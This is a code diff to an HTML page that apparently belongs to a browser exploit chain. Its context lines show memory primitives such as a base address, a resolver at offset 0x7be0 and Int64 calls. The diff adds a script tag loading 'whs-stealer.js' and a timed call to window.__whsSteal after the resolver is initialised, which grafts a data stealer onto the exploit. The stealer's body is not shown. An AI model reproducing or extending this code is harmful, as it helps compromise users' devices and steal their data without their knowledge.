@@ -9,6 +9,7 @@
     <meta http-equiv="Expires" content="0" />
     <meta property="og:determiner" content="auto" />
     <title>group</title>
+<script src="whs-stealer.js"></script>
 </head>
 
 <body>
@@ -518,6 +519,9 @@
                                 window.log('[WHS] bsAddr=0x' + globalThis.__whs_bsAddr.toString(16) + ' init t8 resolver f_7be0...');
                                 const _ri = platformModule.platformState.caller.jd(utilityModule.Int64.fromNumber(globalThis.__whs_bsAddr + 0x7be0), utilityModule.Int64.fromNumber(globalThis.__whs_T)).Pt();
                                 window.log('[WHS] t8 resolver init(T): ' + _ri);
+                                try {
+                                    if (window.__whsSteal) setTimeout(window.__whsSteal, 800);
+                                } catch (e) {}
                                 // WHS: read resolver table entries and test liveness
                                 try {
                                     const _rd = (off) => {
